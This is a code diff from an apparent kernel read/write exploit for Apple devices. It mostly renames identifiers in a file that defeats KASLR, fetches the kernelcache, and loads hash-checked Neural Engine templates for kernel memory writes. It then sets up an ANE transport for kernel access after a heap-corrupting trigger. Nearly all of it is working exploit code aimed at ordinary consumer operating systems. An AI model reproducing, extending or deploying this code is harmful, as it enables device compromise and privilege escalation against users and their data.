@@ -8,12 +8,12 @@
 #import <string.h>
 #import <sys/sysctl.h>
 
-static NSString* const KRWErrorDomain = @"com.0xjohnny.krw";
+static NSString* const kErrorDomain = @"com.0xjohnny.krw";
 
-static const unsigned kKASLRDisclosureTimeoutSeconds = 60;
+static const unsigned kKaslrDisclosureTimeoutSeconds = 60;
 static const NSTimeInterval kActivationQuiesceTimeout = 180.0;
 
-static NSString* SHA256(NSData* data) {
+static NSString* sha256(NSData* data) {
     if (!data || data.length > UINT32_MAX) return @"";
     unsigned char digest[CC_SHA256_DIGEST_LENGTH];
     CC_SHA256(data.bytes, (CC_LONG)data.length, digest);
@@ -24,7 +24,7 @@ static NSString* SHA256(NSData* data) {
     return hex;
 }
 
-static NSString* SysctlString(const char* name) {
+static NSString* sysctl_string(const char* name) {
     size_t size = 0;
     if (sysctlbyname(name, NULL, &size, NULL, 0) != 0 || size == 0) return nil;
     NSMutableData* data = [NSMutableData dataWithLength:size];
@@ -34,7 +34,7 @@ static NSString* SysctlString(const char* name) {
     return [[NSString alloc] initWithBytes:bytes length:size encoding:NSUTF8StringEncoding];
 }
 
-static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint64_t base) {
+static BOOL valid_slide_fields(const KRWKernelLayout* layout, uint64_t slide, uint64_t base) {
     if (!layout) return NO;
     uint64_t expectedBase = 0;
     return !__builtin_add_overflow(layout->staticKernelBase, slide, &expectedBase) && slide && slide < 0x100000000ULL && !(slide & 0x3fff) && base == expectedBase;
@@ -69,7 +69,7 @@ static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint
     uint64_t base = 0;
     uint64_t scratchEnd = 0;
     uint64_t reservedEnd = 0;
-    if (_target.hwxCPUSubtype == 0 || self.scratchAddress == 0 || __builtin_add_overflow(self.scratchAddress, KRWReversibleScratchOffset, &base) ||
+    if (_target.aneSubtype == 0 || self.scratchAddress == 0 || __builtin_add_overflow(self.scratchAddress, KRWReversibleScratchOffset, &base) ||
         __builtin_add_overflow(self.scratchAddress, _layout.scratchSize, &scratchEnd) || __builtin_add_overflow(base, KRWReversibleScratchSpan, &reservedEnd) || reservedEnd > scratchEnd ||
         KRWReversibleScratchOffset + KRWReversibleScratchSpan > KRWExactBindSentinelVectorOffset) {
         return 0;
@@ -90,7 +90,7 @@ static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint
 }
 
 - (BOOL)downloadKernelcacheToURL:(NSURL*)url machine:(NSString*)machine build:(NSString*)build {
-    NSString* board = SysctlString("hw.target");
+    NSString* board = sysctl_string("hw.target");
     if (!board.length) {
         [self emit:@"KASLR kernelcache download unavailable: hw.target is hidden"];
         return NO;
@@ -115,7 +115,7 @@ static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint
 }
 
 - (BOOL)fail:(NSString*)message code:(NSInteger)code error:(NSError**)error {
-    if (error) *error = [NSError errorWithDomain:KRWErrorDomain code:code userInfo:@{NSLocalizedDescriptionKey : message ?: @"unknown failure"}];
+    if (error) *error = [NSError errorWithDomain:kErrorDomain code:code userInfo:@{NSLocalizedDescriptionKey : message ?: @"unknown failure"}];
     return NO;
 }
 
@@ -126,18 +126,18 @@ static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint
     NSURL* url = [[NSBundle bundleForClass:self.class] URLForResource:name withExtension:@"hwx"];
     if (!url) url = [NSBundle.mainBundle URLForResource:name withExtension:@"hwx"];
     NSData* data = url ? [NSData dataWithContentsOfURL:url] : nil;
-    if (!data || data.length != length || ![SHA256(data) isEqualToString:expectedSHA]) {
+    if (!data || data.length != length || ![sha256(data) isEqualToString:expectedSHA]) {
         [self fail:[NSString stringWithFormat:@"template %@ identity mismatch", name] code:10 error:error];
         return nil;
     }
-    uint32_t sourceSubtype = KRWRead32(data, 8);
-    if (KRWRead32(data, 0) != 0xbeefface || KRWRead32(data, 4) != 0x80 || !_target.hwxCPUSubtype || !sourceSubtype) {
+    uint32_t sourceSubtype = krw_read_u32(data, 8);
+    if (krw_read_u32(data, 0) != 0xbeefface || krw_read_u32(data, 4) != 0x80 || !_target.aneSubtype || !sourceSubtype) {
         [self fail:[NSString stringWithFormat:@"template %@ header mismatch", name] code:10 error:error];
         return nil;
     }
-    if (sourceSubtype != _target.hwxCPUSubtype) {
+    if (sourceSubtype != _target.aneSubtype) {
         NSMutableData* retargeted = [data mutableCopy];
-        if (!KRWWrite32(retargeted, 8, _target.hwxCPUSubtype)) {
+        if (!krw_write_u32(retargeted, 8, _target.aneSubtype)) {
             [self fail:[NSString stringWithFormat:@"template %@ architecture retarget failed", name] code:10 error:error];
             return nil;
         }
@@ -147,11 +147,11 @@ static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint
 }
 
 - (BOOL)loadTemplates:(NSError**)error {
-    if (_target.hwxCPUSubtype == 0) {
+    if (_target.aneSubtype == 0) {
         return [self fail:@"runtime target is not resolved" code:10 error:error];
     }
     if (_writeTemplate && _exactWriteTemplate && _zeroTemplate && _zeroMapLayoutReady && _maximumWriteLayoutReady && _exactWriteLayoutReady) return YES;
-    _writeTemplate = [self templateNamed:@(_target.writeTemplate) length:_target.writeTemplateSize sha:@(_target.writeTemplateSHA256) error:error];
+    _writeTemplate = [self templateNamed:@(_target.maximumWrite.name) length:_target.maximumWrite.size sha:@(_target.maximumWrite.sha256) error:error];
     if (!_writeTemplate) return NO;
     // Reuse one 80 KiB write-model buffer. Repeated allocation can enter
     // libmalloc after the trigger has damaged heap metadata and abort the app.
@@ -163,15 +163,15 @@ static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint
             return [self fail:@"write model scratch allocation failed" code:26 error:error];
         }
     }
-    _exactWriteTemplate = [self templateNamed:@(_target.exactWriteTemplate) length:_target.exactWriteTemplateSize sha:@(_target.exactWriteTemplateSHA256) error:error];
+    _exactWriteTemplate = [self templateNamed:@(_target.exactWrite.name) length:_target.exactWrite.size sha:@(_target.exactWrite.sha256) error:error];
     if (!_exactWriteTemplate) return NO;
-    _zeroTemplate = [self templateNamed:@(_target.zeroTemplate) length:_target.zeroTemplateSize sha:@(_target.zeroTemplateSHA256) error:error];
+    _zeroTemplate = [self templateNamed:@(_target.zeroWrite.name) length:_target.zeroWrite.size sha:@(_target.zeroWrite.sha256) error:error];
     if (!_zeroTemplate) return NO;
     NSString* layoutError = nil;
-    KRWHWXSelectWriteLayouts(&_maximumWriteLayout, &_exactWriteLayout);
+    krw_hwx_get_write_layouts(&_maximumWriteLayout, &_exactWriteLayout);
     _maximumWriteLayoutReady = YES;
     _exactWriteLayoutReady = YES;
-    if (!KRWHWXSelectZeroLayout(_target.zeroTemplate, _target.zeroMapCount, &_zeroMapLayout, &layoutError)) {
+    if (!krw_hwx_select_zero_layout(_target.zeroWrite.name, _target.zeroMapCount, &_zeroMapLayout, &layoutError)) {
         return [self fail:[NSString stringWithFormat:@"HWX layout rejected: %@", layoutError ?: @"unknown layout failure"] code:10 error:error];
     }
     _zeroMapLayoutReady = YES;
@@ -181,17 +181,17 @@ static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint
 
 - (BOOL)initializeWithError:(NSError**)error {
     if (self.ready) return YES;
-    NSString* machine = SysctlString("hw.machine") ?: @"";
-    NSString* build = SysctlString("kern.osversion") ?: @"";
+    NSString* machine = sysctl_string("hw.machine") ?: @"";
+    NSString* build = sysctl_string("kern.osversion") ?: @"";
     if (!machine.length || !build.length) {
         return [self fail:@"could not identify the running machine and build" code:11 error:error];
     }
-    uint32_t hwxCPUSubtype = 0;
+    uint32_t aneSubtype = 0;
     NSString* subtypeError = nil;
-    if (!KRWReadANECPUSubtype(&hwxCPUSubtype, &subtypeError)) {
+    if (!krw_read_ane_subtype(&aneSubtype, &subtypeError)) {
         return [self fail:subtypeError ?: @"could not read the ANE CPU subtype" code:11 error:error];
     }
-    const unsigned timeoutSeconds = kKASLRDisclosureTimeoutSeconds;
+    const unsigned timeoutSeconds = kKaslrDisclosureTimeoutSeconds;
     NSURL* cacheURL = [self kernelcacheCacheURLForMachine:machine build:build];
     BOOL preexistingCache = [NSFileManager.defaultManager fileExistsAtPath:cacheURL.path];
     KSLideStatus status = KSLideStatusError;
@@ -218,19 +218,19 @@ static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint
     uint64_t base = result.runtimeKernelBase;
     NSString* targetError = nil;
     _layout = result.kernelLayout;
-    if (!KRWTargetConfigure(&_layout, hwxCPUSubtype, &_target, &targetError)) {
+    if (!krw_target_configure(&_layout, aneSubtype, &_target, &targetError)) {
         return [self fail:[NSString stringWithFormat:@"kernelcache target derivation failed: %@", targetError ?: @"unknown derived target failure"] code:13 error:error];
     }
-    if (result.staticKernelBase != _layout.staticKernelBase || !ValidSlideFields(&_layout, slide, base)) {
+    if (result.staticKernelBase != _layout.staticKernelBase || !valid_slide_fields(&_layout, slide, base)) {
         return [self fail:@"KASLR fields disagree with the derived target" code:13 error:error];
     }
     self.slide = slide;
     self.runtimeKernelBase = base;
     [self emit:@"KASLR resolved; preparing kernel access"];
-    [self emit:[NSString stringWithFormat:@"KRW target derived: ANE subtype %u (%@/%@)", hwxCPUSubtype, machine, build]];
+    [self emit:[NSString stringWithFormat:@"KRW target derived: ANE subtype %u (%@/%@)", aneSubtype, machine, build]];
     if (![self loadTemplates:error]) return NO;
     uint64_t scratch = 0;
-    if (__builtin_add_overflow(_layout.scratchBase, slide, &scratch) || !KRWIsCanonicalKernelAddress(scratch) || _layout.scratchSize < 0x3000) {
+    if (__builtin_add_overflow(_layout.scratchBase, slide, &scratch) || !krw_is_kernel_address(scratch) || _layout.scratchSize < 0x3000) {
         return [self fail:@"scratch address overflow" code:14 error:error];
     }
     NSError* transportError = nil;
@@ -238,11 +238,9 @@ static BOOL ValidSlideFields(const KRWKernelLayout* layout, uint64_t slide, uint
         return [self fail:transportError.localizedDescription code:16 error:error];
     }
     [self emit:@"KRW ANE transport ready"];
-    self.slide = slide;
-    self.runtimeKernelBase = base;
     self.scratchAddress = scratch;
     self.ready = YES;
-    const BOOL isH12 = _target.hwxCPUSubtype == 3;
+    const BOOL isH12 = _target.aneSubtype == 3;
     const BOOL usesComposedExact = _target.transientZeroWrite;
     if (usesComposedExact && !isH12) {
         // These plans use a validated zero carrier followed by the
